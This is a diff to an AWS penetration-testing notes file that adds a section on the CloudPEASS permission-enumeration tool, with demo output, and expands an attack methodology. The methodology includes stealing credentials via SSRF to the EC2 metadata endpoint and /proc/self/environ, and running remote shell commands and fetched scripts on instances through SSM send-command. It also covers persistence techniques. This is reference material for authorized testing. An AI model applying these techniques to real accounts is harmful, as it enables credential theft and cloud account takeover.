@@ -23,6 +23,7 @@ Technical notes, list of tools, scripts and commands that are useful for assessi
      --- Tools: CloudSuite, Prowler, CloudSploit, Cloudsplaining  
 2.4. [Check for known privesc attack vectors in AWS](#24-check-for-known-privesc-attack-vectors-in-aws)  
      --- Discover privilege escalation paths across 10+ AWS services with the tool 'Heimdall'  
+     --- Discover privilege escalation paths with the tool 'CloudPEASS'  
      --- Examples of known privesc attack vectors in AWS (IAM, Lambda, Glue, CodeStar)  
 
 ### III. AWS Penetration Testing  
@@ -2205,7 +2206,225 @@ A comprehensive checklist for evaluating the security posture of an AWS account 
     <SNIP>
     ```
 
-#### 2.4.2 Examples of known privesc attack vectors in AWS (IAM, Lambda, Glue, CodeStar)
+#### 2.4.2 Discover privilege escalation paths with the tool 'CloudPEASS'
+
+- [CloudPEASS](https://github.com/peass-ng/CloudPEASS) 
+  - AWSPEAS enumerates the current AWS principal's permissions and highlights privilege-escalation and sensitive-access opportunities while leaving the target unchanged.
+  - It never calls AWS create, update, delete, invoke, run, start, send, or execute operations.
+  - AWSPEAS uses three permission-free-or-read-only fallbacks:
+    - IAM policy reads:
+      - Reads the current user or role, all paginated inline/attached/group policies, managed-policy default versions, resource scopes, conditions, explicit denies, NotAction, NotResource, and permissions boundaries.
+      - If granular calls are blocked, it tries GetAccountAuthorizationDetails independently.
+    - IAM simulation:
+      - If policy visibility is partial, empty, conditional, or boundary-limited, it tries SimulatePrincipalPolicy.
+      - Simulation is read-only and does not execute the tested actions. Because AWS otherwise evaluates resource-scoped actions against *, AWSPEAS uses explicitly supplied --resource-arn values and safely discovered Secrets Manager ARNs for a second resource-specific pass.
+      - Assumed-role sessions are resolved to their IAM role ARN when IAM permits it. The AWS action catalog falls back to installed botocore models when the online AWS catalog is unavailable.
+    - Live read-only probes:
+      - If both methods above are incomplete, AWSPEAS tests read command families (List, Get, Describe, BatchGet, Head, Lookup, and Search) plus individually reviewed operations from other prefixes, such as FilterLogEvents, Scan, SelectResourceConfig, CheckNoPublicAccess, and ValidateTemplate. A prefix alone does not make an operation safe: calls that change resources or start jobs remain excluded. 
+      - The AWS CLI is optional unless this fallback is needed. Help parsing supports plain, groff, and Unicode bullet formats, with botocore service models as an OS-independent fallback.
+      - Inventory reads run before dependent reads; successful JSON responses supply bounded resource IDs and other required parameters for later reads in the same service.
+      - This can confirm permissions that fabricated IDs cannot test. Large inventory and newly added scan probes use small, validated page sizes or one-item limits, and disable CLI auto-pagination where needed. AWSPEAS keeps only selected identifiers, redacts them from probe logs, and retains the existing dummy-ID fallback. For WorkMail and the WorkSpaces family, AWSPEAS can also recover option-matched resource IDs from successful CloudTrail history; failed-event parameters are rejected to prevent false-positive feedback loops.
+      - Use --aws-services to limit requests or --bruteforce-always to check for resource-policy access even after complete IAM reads.
+    ```
+    ----------------
+    Install via PIP
+    ----------------
+    $ virtualenv -p python3 venv  
+    $ source venv/bin/activate
+    $ pip install -r requirements.txt
+    ```
+    ```
+    -----
+    Help 
+    -----
+    
+     ┌──(venv)─(kali㉿kali)-[~/Documents/Tools/Cloud-AWS/CloudPEASS]
+     └─$ python3 AWSPEAS.py --help
+     usage: AWSPEAS.py [-h] [--profile PROFILE | --access-key-id ACCESS_KEY_ID] [--secret-access-key SECRET_ACCESS_KEY]
+                       [--session-token SESSION_TOKEN] [--region REGION] [--out-json-path OUT_JSON_PATH] [--no-update-rules] [--threads THREADS]
+                       [--debug] [--aws-services AWS_SERVICES] [--resource-arn RESOURCE_ARN] [--skip-iam-policies] [--skip-simulation]
+                       [--skip-bruteforce] [--bruteforce-always] [--skip-managed-policies-guess] [--no-ask]
+     
+     Enumerate the current AWS principal's permissions using read-only methods.
+     Fallback order: IAM policy reads -> IAM simulation -> live read-only CLI probes.
+     No AWS create/update/delete/invoke/run/start/send/execute operation is performed.
+     
+     options:
+       -h, --help            show this help message and exit
+       --profile PROFILE     AWS profile (otherwise use the normal AWS credential chain)
+       --access-key-id ACCESS_KEY_ID
+                             AWS access key ID (prefer environment variables when possible)
+       --secret-access-key SECRET_ACCESS_KEY
+                             AWS secret access key; required with --access-key-id
+       --session-token SESSION_TOKEN
+                             AWS session token for temporary explicit credentials
+       --region REGION       Region for regional probes (session/env region, then us-east-1)
+       --out-json-path OUT_JSON_PATH
+                             Write JSON analysis results to this local path
+       --no-update-rules     Use bundled permission rules without downloading updates
+       --threads THREADS     Concurrent read-only calls (default: 10)
+       --debug               Show failed calls and unhandled probe responses
+       --aws-services AWS_SERVICES
+                             Comma-separated services for live probes, for example: s3,ec2,lambda,iam
+       --resource-arn RESOURCE_ARN
+                             Known ARN to test with resource-specific IAM simulation; repeat the option or pass comma-separated ARNs
+       --skip-iam-policies   Skip identity-policy enumeration
+       --skip-simulation     Skip IAM SimulatePrincipalPolicy
+       --skip-bruteforce     Skip live read-only API probes
+       --bruteforce-always   Run live read-only probes even when policy enumeration is complete
+       --skip-managed-policies-guess
+                             Skip public-dataset managed-policy inference after live probes
+       --no-ask              Do not prompt; use defaults (but stop safely on possible canary credentials)
+
+    ```
+    ```
+    -----------------------------------------------------------------------------
+    Test/PoC in my AWS test environment with a high-privileged account 'Auditor'
+    -----------------------------------------------------------------------------
+
+     ┌──(venv)─(kali㉿kali)-[~/Documents/Tools/Cloud-AWS/CloudPEASS]
+     └─$ python3 AWSPEAS.py --access-key-id AKXXXXXXXXXXXX --secret-access-key XXXXXXXXXXXXXXXXXXXXX --region us-east-2 --out-json-path aws-auditor-account-peass-results.json
+     
+     Starting CloudPEASS analysis for AWS...
+     [i] If you want to learn cloud hacking, check out the trainings at https://training.hacktricks.xyz
+     
+     Getting information about your principal...
+     Account ID: 489XXXXXXXXX
+     Current Principal ARN: arn:aws:iam::489XXXXXXXXX:user/Auditor
+     Principal Type: user
+     Principal Name: Auditor
+     Region used for regional probes: us-east-2
+     Possible canary: False
+     
+     Getting all your permissions...
+     [1/3] Reading identity policies (granular APIs, then account-snapshot fallback)...
+     IAM policy visibility: complete; 9 policy document(s), 19 allowed action pattern(s), 0 explicit deny pattern(s).
+     [2/3] Trying IAM simulation (read-only; it does not execute actions)...
+     Simulating 23201 actions in 233 read-only batches (catalog: AWS Policy Generator)...
+     Simulating permissions: 100%|████████████████████████████████████████████████████████████████████████████████| 232/232 [01:57<00:00,  1.98it/s]
+     [3/3] Earlier methods were complete; live probes are not needed.
+     Permissions boundary detected: arn:aws:iam::aws:policy/SecurityAudit
+     Conditional policies detected (StringEquals).
+     Note: A permissions boundary is present. Static identity-policy allows are candidates; effective access is their intersection with the boundary.
+     Note: Simulator context values were unavailable for: iam:AWSServiceName
+     
+     Found 4 resources with a total of 3414 permissions.
+     Analyzing Permissions: 100%|█████████████████████████████████████████████████████████████████████████████████████| 4/4 [00:00<00:00, 59.55it/s]
+     
+     Detailed Analysis Results:
+     
+     Legend:
+       Critical Permissions - Direct or nearly self-sufficient privilege grants, identity takeover or privileged execution.
+       High Permissions - Sensitive data/secret access or attacks that depend on additional grants or target context.
+       Medium Permissions - Availability/integrity disruption, telemetry tampering, operational changes or incomplete prerequisites.
+       Low/Other Permissions - Less interesting permissions.
+     
+     Resources: arn:aws:iam::489XXXXXXXXX:root
+     Evidence: IAM policy simulator
+     Critical (0): none
+     High (73): airflow-serverless:GetWorkflow, airflow-serverless:GetWorkflowRun, apprunner:DescribeService, appsync:ListApiKeys, autoscaling:DescribeLaunchConfigurations, batch:DescribeJobDefinitions, bedrock-agentcore:GetApiKeyCredentialProvider, bedrock-agentcore:GetOauth2CredentialProvider, bedrock-agentcore:GetPaymentCredentialProvider, bedrock-agentcore:GetTokenVault, bedrock-agentcore:ListApiKeyCredentialProviders, bedrock-agentcore:ListOauth2CredentialProviders, bedrock-agentcore:ListPaymentCredentialProviders, chime:ListAttendees, chime:ListChannelMessages, chime:ListVoiceConnectorTerminationCredentials, cloudfront:GetDistribution, cloudfront:GetDistributionConfig, cloudfront:GetFunction, cloudfront:GetStreamingDistributionConfig, cloudfront:ListDistributions, cloudtrail:LookupEvents, cloudwatch:GetDashboard, codebuild:BatchGetProjects, codebuild:ListSourceCredentials, codedeploy:ListGitHubAccountTokenNames, codepipeline:GetJobDetails, codepipeline:GetPipeline, codepipeline:GetPipelineExecution, cognito-idp:DescribeIdentityProvider
+    ... 23 more high permission(s); use --out-json-path for the complete list.
+     Medium (35): access-analyzer:CheckAccessNotGranted, access-analyzer:CheckNoNewAccess, access-analyzer:CheckNoPublicAccess, access-analyzer:ValidatePolicy, acm:SearchCertificates, aws-external-anthropic:CallWithBearerToken, bedrock-agentcore:GatewayGetWebACLForResource, bedrock-agentcore:GatewayListResourcesForWebACL, bedrock-mantle:CallWithBearerToken, bedrock:CheckIngestedDocumentAcl, bedrock:ExportAutomatedReasoningPolicyVersion, bedrock:ValidateFlowDefinition, braket:SearchJobs, braket:SearchQuantumTasks, cleanrooms:PreviewPrivacyImpact, config:DeliverConfigSnapshot, config:SelectAggregateResourceConfig, config:SelectResourceConfig, datapipeline:EvaluateExpression, datapipeline:QueryObjects, datapipeline:ValidatePipelineDefinition, ec2:SearchLocalGatewayRoutes, ec2:SearchTransitGatewayMulticastGroups, ec2:SearchTransitGatewayRoutes, ecr:BatchCheckLayerAvailability, events:TestEventPattern, iam:GenerateCredentialReport, iam:GenerateServiceLastAccessedDetails, iam:SimulateCustomPolicy, iam:SimulatePrincipalPolicy, identitystore:IsMemberInGroups, inspector:PreviewAgents, sdb:DomainMetadata, sns:CheckIfPhoneNumberIsOptedOut, support-console:CheckSubscription
+     Low/other (3287): a4b:ListSkills, access-analyzer:GetAccessPreview, access-analyzer:GetAnalyzedResource, access-analyzer:GetAnalyzer, access-analyzer:GetArchiveRule, access-analyzer:GetFinding, access-analyzer:GetFindingRecommendation, access-analyzer:GetFindingsStatistics, access-analyzer:GetGeneratedPolicy, access-analyzer:ListAccessPreviewFindings, access-analyzer:ListAccessPreviews, access-analyzer:ListAnalyzedResources, access-analyzer:ListAnalyzers, access-analyzer:ListArchiveRules, access-analyzer:ListFindings, access-analyzer:ListPolicyGenerations, access-analyzer:ListTagsForResource, account-access:GetApplication, account-access:GetEntitlement, account-access:ListApplications, account-access:ListEntitlements, account-access:ListTagsForResource, 
+       ... 3237 more low/other permission(s); use --out-json-path for the complete list.
+     
+     --------------------------------------------------------------------------------
+     
+     Resources: arn:aws:iam::489XXXXXXXXX:role/AssumeRoleTest
+     Evidence: IAM policies
+     Critical (1): sts:AssumeRole
+     High (0): none
+     Medium (0): none
+     Low/other (0): none
+     
+     --------------------------------------------------------------------------------
+     
+     Resources: arn:aws:iam::489XXXXXXXXX:user/*
+     Evidence: IAM policies
+     Critical (2): iam:AttachRolePolicy, iam:AttachUserPolicy
+     High (0): none
+     Medium (0): none
+     Low/other (0): none
+     
+     --------------------------------------------------------------------------------
+     
+     Resources: arn:aws:iam::489XXXXXXXXX:root
+     Evidence: IAM policies
+     Critical (7): *, autoscaling:*, cloudwatch:*, ec2:*, elasticloadbalancing:*, s3-object-lambda:*, s3:*
+     High (3): s3-object-lambda:Get*, s3:Get*, s3:ListBucket
+     Medium (1): iam:CreateServiceLinkedRole
+     Low/other (5): s3-object-lambda:List*, s3:Describe*, s3:HeadBucket, s3:List*, s3:ListAllMyBuckets
+     
+     --------------------------------------------------------------------------------
+     
+     Analysis completed successfully!
+     
+    ```
+    ```
+    -------------------------------------------------------------------------------
+    Test/PoC in my AWS test environment with a low-privileged account 'Testuser'
+    -------------------------------------------------------------------------------
+
+     ┌──(venv)─(kali㉿kali)-[~/Documents/Tools/Cloud-AWS/CloudPEASS]
+     └─$ python3 AWSPEAS.py --access-key-id AKXXXXXXXXXXX --secret-access-key XXXXXXXXXXXXXXXXXXXX --region us-east-2  --out-json-path aws-testuser-account-peass-results.json
+     
+     Starting CloudPEASS analysis for AWS...
+     [i] If you want to learn cloud hacking, check out the trainings at https://training.hacktricks.xyz
+     
+     Getting information about your principal...
+     Account ID: 489XXXXXXXXX
+     Current Principal ARN: arn:aws:iam::489XXXXXXXXX:user/Testuser
+     Principal Type: user
+     Principal Name: Testuser
+     Region used for regional probes: us-east-2
+     Possible canary: False
+     
+     Getting all your permissions...
+     [1/3] Reading identity policies (granular APIs, then account-snapshot fallback)...
+     Some granular IAM reads were denied or unavailable; trying GetAccountAuthorizationDetails as an independent fallback...
+     IAM policy visibility: none; 0 policy document(s), 0 allowed action pattern(s), 0 explicit deny pattern(s).
+     [2/3] Trying IAM simulation (read-only; it does not execute actions)...
+     Simulating 23201 actions in 233 read-only batches (catalog: AWS Policy Generator)...
+     IAM simulation is not authorized (AccessDenied); skipping the remaining 232 batch(es).
+     [3/3] Trying live read-only AWS API probes. No create, update, delete, invoke, run, start, send, or execute operations are used.
+     Starting permission enumeration...
+     Getting commands to test: 100%|██████████████████████████████████████████████████████████| 412/412 [02:11<00:00,  3.14it/s]
+     Discovering resource IDs:  24%|██████████████████████████████████▌   | 558/2289 [03:21<12:12,  2.36it/s][+] Read access (confirmed): dynamodb describe-endpoints (/usr/bin/aws --cli-connect-timeout 5 --cli-read-timeout 10 --region us-east-2 dynamodb describe-endpoints) (dynamodb:DescribeEndpoints)
+     Discovering resource IDs:  34%|████████████████████████████████████████████████▍  | 780/2289 [04:47<10:41,  2.35it/s][+] Read access (confirmed): elasticbeanstalk describe-applications (/usr/bin/aws --cli-connect-timeout 5 --cli-read-timeout 10 --region us-east-2 elasticbeanstalk describe-applications) (elasticbeanstalk:DescribeApplications)
+     Discovering resource IDs:  34%|████████████████████████████████████████████████▋ | 784/2289 [04:48<06:58,  3.59it/s][+] Read access (confirmed): elasticbeanstalk describe-application-versions (/usr/bin/aws --cli-connect-timeout 5 --cli-read-timeout 10 --region us-east-2 elasticbeanstalk describe-application-versions) (elasticbeanstalk:DescribeApplicationVersions)
+     <SNIP>
+     
+     [+] Permission enumeration completed.
+     Response-derived IDs confirmed 0 read probe(s) in 4 bounded attempt(s).
+     Try public managed-policy inference from the read permissions found? (Y/n): n
+     Note: Could not enumerate simulator context keys; conditional results may be incomplete.
+     IAM fallback summary: 7 read call(s) failed (7 authorization failure(s)); other methods continued where possible.
+     
+     Found 1 resources with a total of 46 permissions.
+     Analyzing Permissions: 100%|██████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████████| 1/1 [00:00<00:00,  3.25it/s]
+     Results saved to aws-testuser-account-peass-results.json
+     
+     Detailed Analysis Results:
+     
+     Legend:
+       Critical Permissions - Direct or nearly self-sufficient privilege grants, identity takeover or privileged execution.
+       High Permissions - Sensitive data/secret access or attacks that depend on additional grants or target context.
+       Medium Permissions - Availability/integrity disruption, telemetry tampering, operational changes or incomplete prerequisites.
+       Low/Other Permissions - Less interesting permissions.
+     
+     Resources: arn:aws:iam::489XXXXXXXXX:root
+     Evidence: live read-only probes
+     Critical (0): none
+     High (0): none
+     Medium (1): s3:Ls
+     Low/other (45): backup:ListTags, bedrock:GetProvisionedModelThroughput, cloud9:DescribeEnvironmentStatus, cloud9:DescribeEnvironments, configure:List, configure:ListProfiles, dynamodb:DescribeEndpoints, elasticbeanstalk:DescribeApplicationVersions, elasticbeanstalk:DescribeApplications, elasticbeanstalk:DescribeEnvironments, elasticbeanstalk:DescribeEvents, elasticbeanstalk:ListAvailableSolutionStacks, elasticbeanstalk:ListPlatformVersions, iam:GetAccountPasswordPolicy, kms:DescribeKey, kms:GetKeyPolicy, kms:GetKeyRotationStatus, kms:GetPublicKey, kms:ListGrants, kms:ListKeyPolicies, kms:ListKeyRotations, kms:ListResourceTags, kms:ListRetirableGrants, quicksight:DescribeDataSet, quicksight:DescribeDataSetPermissions, quicksight:DescribeDataSetRefreshProperties, quicksight:DescribeFolder, quicksight:DescribeFolderPermissions, quicksight:DescribeFolderResolvedPermissions, quicksight:DescribeIngestion, quicksight:DescribeRefreshSchedule, quicksight:DescribeVPCConnection, quicksight:ListFolderMembers, quicksight:ListIngestions, quicksight:ListRefreshSchedules, quicksight:ListVPCConnections, redshift-serverless:GetCustomDomainAssociation, redshift-serverless:GetNamespace, redshift-serverless:GetWorkgroup, route53:GetCheckerIpRanges, route53:GetGeoLocation, route53:ListGeoLocations, s3:ListAllMyBuckets, sts:GetCallerIdentity, workspaces:DescribeTags
+     
+     --------------------------------------------------------------------------------
+     
+     Analysis completed successfully!
+
+     ```   
+#### 2.4.3 Examples of known privesc attack vectors in AWS (IAM, Lambda, Glue, CodeStar)
 
 ###### Privilege escalation - Abusing IAM permissions
 
@@ -2327,91 +2546,157 @@ Link - https://aws.amazon.com/pt/security/penetration-testing/
     
 #### 3.2.2. Classic AWS penetration testing methodology
 
-  - STEP 1 - Scanning and Enumeration
+  - **STEP 1 - External reconnaissance and discovery without AWS credentials** 
+    > Objective: Discover the AWS attack surface without possessing AWS credentials.
     + Use tools like:
       + [S3_objects_check](https://github.com/nccgroup/s3_objects_check)
       + [S3Scanner](https://github.com/sa7mon/S3Scanner) 
       + [Cloud_enum](https://github.com/initstring/cloud_enum)
       + ...
+    + Identify publicly exposed AWS assets and services.
+    + Enumerate public S3 buckets and exposed storage resources.
+    + Identify exposed application endpoints hosted on AWS.
+    + Discover AWS account identifiers where publicly available.
+    + Identify exposed EC2 services and network interfaces.
+    + Identify publicly accessible ECR repositories.
+    + Discover exposed API Gateway endpoints.
+    + Identify leaked AWS credentials in public repositories and code repositories.
+    + Identify exposed configuration files and application secrets.
+    + Identify publicly accessible Lambda function endpoints.
+    + Review DNS records and AWS-related infrastructure.
     + Discover and loot public S3 Buckets
     + Discover and loot public Amazon Elastic Block Store (EBS) snapshots
     + Discover and loot public Amazon Machine Images (AMIs)
     + Detect Public Resource Exposure via Session Policy Error Messages
     + ...
 
-  - STEP 2 - Gaining Access
+  - **STEP 2 - Gaining Access**
+    > Objective: Obtain and validate the first AWS credentials.
     + Find clear-text AWS credentials hardcoded in a config file, a script, or log files stored in:
       + unprotected S3 buckets
       + unprotected Amazon Machine Images (AMIs) 
       + unprotected Github / Gitlab / JFrog repositories
       + ...
-        
     + Abuse an insecure AssumeRole trust policy
       + Enumerate exposed ARNs from public sources (e.g., it could be leaked in code, GitHub, CI logs, Web responses, etc)
       + Test whether the target account’s trust policies allows us to assume it
       + Observe whether AWS returns temporary credentials
-        
     + Steal IAM Credentials and Event Data from Lambda
       + In Lambda, IAM credentials are passed into the function via environment variables. The benefit for the adversary is that these credentials can be leaked via file read
         vulnerabilities such as XML External Entity attacks or SSRF that allows the file protocol. This is because "everything is a file".
       + IAM credentials can be accessed via reading /proc/self/environ.
-        
     + Steal EC2 Metadata Credentials via SSRF
       + If the EC2 instance is configured to use the default instance metadata service version 1, it is possible to steal IAM credentials from the instance without getting
         code execution on it.
       + This can be done by abusing existing applications running on the host. By exploiting common vulnerabilities such as server side request forgery (SSRF) or XML external
         entity (XXE) flaws, an adversary can coerce an application running on the host to retrieve those IAM credentials.
         (http://169.254.169.254/latest/meta-data/iam/security-credentials/<xxx>)
-    
     + Find and exploit a critical vulnerability (e.g., webshell upload) on a Website hosted on a EC2 Windows or Linux VM  
       then found AWS credentials hardcoded in a config file, a script, or log files stored on the EC2 VM  
+    + Identify leaked AWS access keys in source code, repositories, and configuration files.
+    + Identify AWS credentials stored in CI/CD pipelines or exposed on compromised developer workstations.
+    + Identify credentials exposed through misconfigured applications.
+    + Evaluate exposed federated authentication configurations.
+    + Once you gain access to AWS credentials:
+      + Validate the obtained AWS credentials.
+      + Identify the AWS account and IAM identity associated with the credentials.
+      + Determine the initial permissions associated with the compromised identity.
     + ...
 
-  - STEP 3 - Privilege Escalation
+  - **STEP 3 - Privilege Escalation**
+    > Objective: Identify whether the initially compromised AWS identity can obtain additional privileges.
     + Discover privilege escalation paths across multiple AWS services with tools like:
       + [HEIMDALL](https://github.com/DenizParlak/heimdall)
       + [CloudPEASS](https://github.com/peass-ng/CloudPEASS)
-      + ...
+    + IAM privilege escalation paths: Review permissions involving IAM policy modification, role management, and permission boundaries.
+    + Look for excessive iam:PassRole permissions.
+    + Look for overly permissive IAM policies.
+    + Look for insecure AssumeRole trust policies.
+    + Evaluate privilege escalation through Lambda execution roles.
+    + Assess EC2 instance profile permissions.
+    + Review ECS task role permissions.
+    + Assess EKS IAM integration and workload identities.
+    + Identify cross-account privilege escalation opportunities (only for accounts in the scope of the pentest).
+    + Look for excessive KMS permissions.
+    + ...
     
-  - STEP 4 - Post-Exploitation
-    + Run OS commands on EC2 VMs with 'Send Command'
-      + After achieving privilege escalation, you may attempt to execute OS‑level commands and access EC2 VM instances along with the data they host.  
-      ```
-      Example 1
-      ----------
-      ✓ Send arbitrary shell commands to EC2 instances from the AWS CLI via the following:
-      
-        aws ssm send-command \
-        --instance-ids "i-00000000000000000" \
-        --document-name "AWS-RunShellScript"
-        --parameters commands="*shell commands here*"
-      
-      ✓ If you would like to retrieve the output, make a note of the CommandId returned to you in the Send Command call.  
-        After a short period of time (to let the command run) you can use this Id to lookup the results.
-        You can do this with the following:
-      
-        aws ssm list-command-invocations \
-        --command-id "command_id_guid" \
-        --details
-      ```
-      ```
-      Example 2 
-      ----------
-      ✓ It downloads from remote locations scripts and executes them. It supports S3 Buckets and GitHub repositories.
-        It works for both UNIX and Windows machines.
-
-        aws ssm send-command --document-name "AWS-RunRemoteScript" \
-        --instance-id i-06ae9883fe6e5d721 \
-        --parameters '{"sourceType":["S3"], "sourceInfo":["{\"path\":\"s3://my-bucket/script.sh\"}"]}'
-      ```
-    + Abuse insecure AssumeRole trust policies for lateral movement
-    + Abusing Elastic container registry for lateral movement
+  - **STEP 4 - Post-Exploitation**
+    > Objective: Assess the impact of the compromised AWS identity by identifying and safely exploiting security misconfigurations, excessive permissions, and vulnerabilities to demonstrate the potential risks, resource access, and business impact.
+    + Compute and infrastructure access
+      + Abuse EC2 permissions to access instances and assess the sensitive information they host.
+      + Abuse AWS Systems Manager (Send Command) to assess OS-level command execution capabilities on EC2 instances.
+        - Run OS commands on EC2 VMs with 'Send Command'
+          - After achieving privilege escalation, you may attempt to execute OS‑level commands and access EC2 VM instances along with the data they host.  
+           ```
+           Example 1
+           ----------
+           ✓ Send arbitrary shell commands to EC2 instances from the AWS CLI via the following:
+           
+             aws ssm send-command \
+             --instance-ids "i-00000000000000000" \
+             --document-name "AWS-RunShellScript"
+             --parameters commands="*shell commands here*"
+           
+           ✓ If you would like to retrieve the output, make a note of the CommandId returned to you in the Send Command call.  
+             After a short period of time (to let the command run) you can use this Id to lookup the results.
+             You can do this with the following:
+           
+             aws ssm list-command-invocations \
+             --command-id "command_id_guid" \
+             --details
+           ```
+           ```
+           Example 2 
+           ----------
+           ✓ It downloads from remote locations scripts and executes them. It supports S3 Buckets and GitHub repositories.
+             It works for both UNIX and Windows machines.
+     
+             aws ssm send-command --document-name "AWS-RunRemoteScript" \
+             --instance-id i-06ae9883fe6e5d721 \
+             --parameters '{"sourceType":["S3"], "sourceInfo":["{\"path\":\"s3://my-bucket/script.sh\"}"]}'
+           ```
+      + Abuse EC2 instance profile permissions to access to additional AWS resources.
+      + Abuse Lambda execution roles to access to resources and services available to serverless workloads.
+      + Abuse ECS task permissions to access to containerized workloads and associated AWS resources.
+      + Abuse EKS permissions to assess access to Kubernetes clusters, workloads, and associated resources.
+      + Access EC2 user data to identify exposed credentials, configuration files, and sensitive information.
+    + Container and registry exploitation
+      + Abuse Amazon ECR permissions to access container repositories and assess exposure of container images.
+      + Access container images to identify embedded credentials, API keys, and sensitive configuration.
+      + Abuse ECS task definitions to assess exposure of environment variables, secrets references, and execution roles.
+      + Abuse container workload permissions to assess access to additional AWS resources.
+    + Secrets and sensitive information exposure
+      + Abuse AWS Secrets Manager permissions to assess access to stored credentials, API keys, and database secrets.
+      + Abuse SSM Parameter Store permissions to sensitive application configuration and stored parameters.
+      + Abuse S3 permissions to access sensitive files, backups, application data, and configuration files.
+      + Abuse EBS snapshot permissions to assess access to potentially sensitive disk data.
+      + Abuse RDS permissions to assess database access and sensitive information.
+      + Abuse DynamoDB permissions to assess access to application data and database records.
+      + Abuse KMS permissions to assess access to encryption keys and the potential impact on protected data.
+    + Network and internal infrastructure
+      + Abuse VPC connectivity to assess access to internal workloads and network segments.
+      + Abuse security group permissions to identify opportunities for unauthorized network access.
+      + Abuse VPC peering configurations to assess access to resources across interconnected VPCs.
+      + Abuse Transit Gateway connectivity to assess access to resources across connected AWS environments.
+      + Abuse VPC endpoint permissions to assess access to internal AWS services.
+      + Abuse load balancer configurations to assess access to exposed applications and backend services.
+      + Abuse Route 53 permissions to assess unauthorized DNS configuration changes.
+    + Cross-account access and data exposure
+      + Abuse cross-account resource permissions to assess access to resources belonging to other AWS accounts in the scope of the pentest.
+      + Abuse accessible IAM roles to assess the reach of the compromised identity across in-scope AWS accounts in the scope of the pentest.
+      + Access sensitive business data to evaluate the potential impact of compromised AWS credentials.
+      + Assess data modification and deletion permissions to identify potential integrity and availability impacts.
+      + Assess cross-region resource access to identify additional data exposure risks.
+      + Assess encryption boundaries to determine whether accessible KMS permissions undermine data confidentiality.
+    + Abuse insecure AssumeRole trust policies for lateral movement and privilege escalation.
+    + Abuse insecure/overly permissive IAM policies to get full take over of the AWS account.
     + Get IAM credentials from a console session
       + When performing a penetration test or red team assessment, it is not uncommon to gain access to a developer's machine.
         This presents an opportunity for you to jump into AWS infrastructure via credentials on the system.
         For a myriad of reasons you may not have access to credentials in the .aws folder, but instead have access to their browser's session cookies (for example via cookies.sqlite in FireFox).
     + ...
-  - STEP 5 - Persistence
+  - **STEP 5 - Persistence**
+    > Objective: Evaluate whether an attacker could maintain unauthorized access to the AWS environment.
     + Numerous persistence techniques exist:
       + Establish persistence using 'iam:CreateAccessKey', 'iam:CreateLoginProfile', 'iam:UpdateAssumeRolePolicy', etc.
       + Establish persistence using a Lambda function
